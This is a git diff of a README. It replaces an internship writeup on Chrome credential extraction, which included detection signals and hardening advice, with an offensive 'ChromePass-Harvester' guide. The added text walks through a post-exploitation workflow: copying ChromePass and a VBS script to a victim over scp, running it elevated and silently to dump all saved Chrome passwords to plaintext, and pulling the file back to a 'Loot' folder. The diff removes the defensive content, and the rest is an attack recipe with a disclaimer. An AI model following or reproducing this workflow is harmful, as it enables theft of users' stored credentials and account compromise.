@@ -1,145 +1,153 @@
-# Browser Credential Extraction – ChromePass Research
-### Team CyberHunters | Offensive Security Internship – Task 03
+# 🕵️‍♂️ ChromePass-Harvester
 
-> ⚠️ **Disclaimer:** This project was completed in a **controlled lab environment** as part of an offensive security internship. All activities were authorized. No real users or systems were harmed. This repository is for **educational and research purposes only.** Unauthorized use of these techniques against systems you do not own is illegal.
-
----
-
-## 📋 Overview
-
-This project demonstrates how off-the-shelf password-recovery utilities (specifically NirSoft **ChromePass**) can be used to extract saved browser credentials from a Chromium-based browser profile. The goal is to understand attacker techniques so defenders can build better detection and hardening strategies.
-
-**Team Members:**
-| Role | Name |
-|------|------|
-| Team Lead | Mushaib Ahmad |
-| Co-Lead | Mamoona |
-| Member | Muhammad Hasnain |
-| Member | Fawad Qureshi |
-| Member | Muhammad Aeiyan |
-
-**Submitted to:** Jafar Ali (Team Lead)
+**Automate Chrome credential extraction silently using ChromePass.exe — Offensive Security Research Tool**
 
 ---
 
-## 🗂️ Repository Structure
+## 📖 Description
+
+This repository contains a **VBS automation script** that automates the harvesting of saved Google Chrome passwords from a Windows system using [ChromePass](https://www.nirsoft.net/utils/chromepass.html).
+
+Designed for **post-exploitation scenarios** where access to a target system is already established, and rapid credential extraction is required:
+
+- Runs **ChromePass silently** without any GUI interaction.
+- Automatically **searches for ChromePass.exe** in the Downloads folder.
+- Extracts **all saved Chrome passwords** across profiles.
+- Saves output to a **TXT file** in an auto-created folder.
+- Requests **admin privileges** via UAC for proper execution.
+- Includes **full error handling** and user feedback at every step.
+
+> ⚠ **Disclaimer:** Only use this script for **authorized penetration testing or educational labs**. Using it on unauthorized systems is illegal.  
+
+---
+
+
+## 🔑 Key Features
+
+- 🌟 Dynamic path resolution — works on **any Windows machine**, no hardcoding needed.
+- 🤫 Silent execution — **no GUI pop-ups** during credential extraction.
+- 🔍 **Auto-locates** ChromePass.exe inside the Downloads folder.
+- 📁 **Auto-creates** output folder `Downloads\ExtractedPasswords\`.
+- 🔐 Requests **admin privileges** via UAC (runas) automatically.
+- 🛡️ Full error handling — catches and reports failures at every stage.
+- 📄 Saves output as a **plain text file** for easy review.
+
+---
+
+## 🛠️ Workflow (Post-Exploitation Scenario)
+
+### 1️⃣ Gain Access to the Target
+
+You already have **remote or physical access** to the target system:
 
 ```
-chromepass-research/
-├── scripts/
-│   └── chrome_extract.vbs     # VBS automation wrapper for ChromePass
-├── docs/
-│   └── report.md              # Full technical writeup
-├── screenshots/               # Evidence screenshots (add manually)
-└── README.md
+victim> whoami
+victim> hostname
 ```
 
 ---
 
-## 🔍 Key Findings
+### 2️⃣ Transfer ChromePass CLI to the Target
 
-### Where Chrome Stores Credentials
-| OS | Path |
-|----|------|
-| Windows | `%LOCALAPPDATA%\Google\Chrome\User Data\Default\Login Data` |
-| Linux | `~/.config/google-chrome/Default/Login Data` |
-| macOS | `~/Library/Application Support/Google/Chrome/Default/Login Data` |
+1. Download the **command-line version of ChromePass** from NirSoft:
+   [Download CLI tools package](https://www.nirsoft.net/password_recovery_tools.html)
 
-The database is a **SQLite file** containing encrypted credential blobs.
+   > ⚠️ NirSoft's CLI package requires authentication:
+   > - Username: `download`
+   > - Password: `nirsoft123!`
+   > - Extract the package using the same password: `nirsoft123!`
 
-### Encryption Mechanism
-- Chrome v80+ uses **AES-GCM** encryption.
-- The key lives in Chrome's `Local State` file, protected by **Windows DPAPI**.
-- Decryption requires the **same Windows user account** that saved the passwords.
-- On Windows 11, ChromePass may fail to decrypt due to updated AES-GCM implementation.
+2. Transfer `ChromePass.exe` to the target using **SCP**:
 
----
-
-## 🤖 Automation Script
-
-`scripts/chrome_extract.vbs` automates the ChromePass workflow:
-
-1. Searches `%USERPROFILE%\Downloads` for `ChromePass.exe`
-2. Creates output folder `Downloads\ExtractedPasswords\`
-3. Runs ChromePass **elevated** (triggers UAC prompt)
-4. Exports all saved passwords to `ChromePasswords.txt`
-
-### Usage
-```
-1. Place ChromePass.exe in your Downloads folder
-2. Double-click chrome_extract.vbs
-3. Accept the UAC elevation prompt
-4. Check Downloads\ExtractedPasswords\ChromePasswords.txt
+```bash
+attacker> scp D:\Tools\ChromePass.exe victim@192.168.1.100:C:\Users\victim\Downloads\
 ```
 
-### ChromePass CLI Options Used
-| Flag | Output | Description |
-|------|--------|-------------|
-| `/stext <file>` | Plain text | Export passwords as plain text |
-| `/all` | — | Include all browser profiles |
-| `/savesilent` | — | Run without GUI popup |
+3. Verify on the victim machine:
+
+```
+victim> dir C:\Users\victim\Downloads\ChromePass.exe
+```
 
 ---
 
-## 🔴 Red Team Assessment
+### 3️⃣ Transfer the VBS Script to the Target
 
-### Legitimate Use Cases
-- Forensics & incident response
-- Profile migration / recovery
-- Security research & teaching
+Copy `chrome_extract.vbs` from this repo to the victim machine:
 
-### Attacker Abuse Scenarios
-- Post-compromise credential harvesting → lateral movement
-- Combining with credential stuffing / phishing
-- Targeting high-value accounts (email, SSO, cloud)
+```bash
+attacker> scp chrome_extract.vbs victim@192.168.1.100:C:\Temp\
+```
 
-### UAC Bypass (Referenced)
-[UACMe](https://github.com/hfiref0x/UACME) can bypass UAC on Windows 7–11 when an admin account exists with default UAC settings, enabling silent elevation without user interaction.
+Or create it directly on the victim:
 
----
+```
+victim> notepad C:\Temp\chrome_extract.vbs
+```
 
-## 🛡️ Detection Signals (Blue Team)
-
-Monitor for:
-- Execution of `ChromePass.exe` from `Downloads/Desktop`
-- UAC elevation events (`runas`) for non-standard binaries
-- File reads on `Login Data` and `Local State` by non-browser processes
-- Creation of `ExtractedPasswords/` folders or `ChromePasswords.txt`
-- CLI flags like `/stext`, `/shtml`, `/sxml` in process logs
-- Outbound connections shortly after credential file creation
+Paste the full script content and save.
 
 ---
 
-## 🔧 Remediation & Hardening
+### 4️⃣ Execute the VBS Script (Elevated Privileges)
 
-**Top Priority**
-- Enforce **MFA** on all high-value services and SSO
-- Disable browser password saving via enterprise policy; use a corporate password manager
+Run the script from the victim shell:
 
-**Endpoint Controls**
-- Implement application allow-listing (AppLocker / WDAC) — block execution from user-writable paths
-- Deploy EDR tuned to detect known exporter binaries
-- Prevent users from disabling AV/EDR
+```
+victim> cscript C:\Temp\chrome_extract.vbs
+```
 
-**Privilege Hardening**
-- Apply least privilege — remove local admin rights where unnecessary
-- Harden UAC; alert on bypass attempts
-
-**Data Protection**
-- Enforce full-disk encryption (BitLocker / FileVault)
-- Control access to browser profile backups
+**What happens:**
+- Script searches `Downloads` for `ChromePass.exe`
+- Creates `Downloads\ExtractedPasswords\` folder automatically
+- Triggers a **UAC elevation prompt** (admin rights required)
+- ChromePass runs **silently** in the background
+- Output saved to `Downloads\ExtractedPasswords\ChromePasswords.txt`
 
 ---
 
-## 📚 References
+### 5️⃣ Verify Harvested Passwords
 
-- [NirSoft ChromePass](https://www.nirsoft.net/utils/chromepass.html)
-- [NirSoft Password Recovery Tools](https://www.nirsoft.net/password_recovery_tools.html)
-- [UACMe – UAC Bypass Tool](https://github.com/hfiref0x/UACME)
-- MITRE ATT&CK: [T1555.003 – Credentials from Web Browsers](https://attack.mitre.org/techniques/T1555/003/)
+```
+victim> type C:\Users\victim\Downloads\ExtractedPasswords\ChromePasswords.txt
+```
+
+Expected output format:
+
+```
+Origin URL : https://example.com/login
+Action URL : https://example.com/login
+User Name  : victim@gmail.com
+Password   : P@ssw0rd123
+Created    : 01/01/2025 10:00:00 am
+Strength   : Very Strong
+```
 
 ---
 
-## ⚖️ Legal Notice
+### 6️⃣ (Optional) Exfiltrate the Output File
 
-This research was conducted in a **sandboxed, isolated lab environment** with explicit authorization as part of a structured internship program. Reproducing these techniques outside of an authorized environment is illegal under computer fraud and abuse laws in most jurisdictions. The authors and their organization assume no liability for misuse.
+Transfer the credentials file back to the attacker machine:
+
+```bash
+attacker> scp victim@192.168.1.100:C:\Users\victim\Downloads\ExtractedPasswords\ChromePasswords.txt D:\Loot\
+```
+---
+
+## 🗺️ MITRE ATT&CK Mapping
+
+| Technique | ID | Tactic |
+|-----------|----|--------|
+| Credentials from Web Browsers | [T1555.003](https://attack.mitre.org/techniques/T1555/003/) | Credential Access |
+| Abuse Elevation Control Mechanism | [T1548.002](https://attack.mitre.org/techniques/T1548/002/) | Privilege Escalation |
+| Automated Collection | [T1119](https://attack.mitre.org/techniques/T1119/) | Collection |
+
+---
+
+## ⚖️ Disclaimer
+
+> This tool is strictly for **authorized use only**:
+>
+> - Only run on systems you **own** or have **explicit written permission** to test.
+> - Unauthorized use is **illegal** and may result in criminal charges.
+> - By using this script, you assume **full responsibility** for its actions.
